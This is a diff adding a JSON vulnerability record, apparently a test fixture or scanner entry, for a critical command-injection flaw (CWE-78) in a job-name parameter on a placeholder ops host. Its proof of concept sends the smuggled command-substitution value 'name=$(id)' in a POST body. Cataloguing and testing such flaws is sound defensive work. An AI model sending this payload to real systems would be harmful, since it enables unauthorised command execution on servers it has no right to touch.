@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0015",
+  "vuln_type": "rce",
+  "cwe": "CWE-78",
+  "title": "任务名参数命令替换注入",
+  "severity": "critical",
+  "target": {"scheme": "https", "host": "ops.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://ops.example.com/api/job",
+    "headers": {
+      "User-Agent": "curl/8.0.1",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "https://ops.example.com/"
+    },
+    "query": {},
+    "body": "name=$(id)",
+    "client_ip": "203.0.113.66"
+  },
+  "description": "name 参数进入 $(...) 命令替换执行"
+}
